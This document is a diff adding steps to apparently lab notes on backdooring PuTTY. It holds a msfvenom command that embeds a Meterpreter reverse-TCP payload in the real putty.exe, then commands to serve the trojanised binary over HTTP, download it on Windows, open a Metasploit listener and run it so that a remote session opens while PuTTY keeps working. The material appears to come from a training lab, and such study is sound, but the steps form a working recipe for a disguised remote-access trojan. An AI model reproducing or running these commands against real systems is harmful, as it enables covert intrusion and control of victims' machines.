@@ -156,3 +156,37 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=10.0.17.41 LPORT=7777 -f e
 `-x` - use the real putty.exe as the template 
 `-k` - keeps the original execution untouched to not disturb operability
 `o` - output the backdoored binary. 
+
+## Transfer Putty 
+---
+- Kill uploadserver if it is still running on Kali 
+```
+cd ~/Desktop
+python3 -m http.server 8000
+```
+On Windows: 
+```
+curl.exe http://10.0.17.39:8000/putty_bd.exe -o putty_bd.exe
+```
+## Set up on Metasploit listener
+---
+On Kali 
+```
+msfconsole -q
+
+use exploit/multi/handler
+set payload windows/x64/meterpreter/reverse_tcp
+set LHOST 10.0.17.39
+set LPORT 6666
+exploit -j
+```
+## Execution 
+On Windows:
+```
+.\putty_bd.exe
+```
+Verify that: 
+- PuTTy works 
+- Meterpreter session established 
+
+## VIDEO DEMO: Backdoor execution](url)
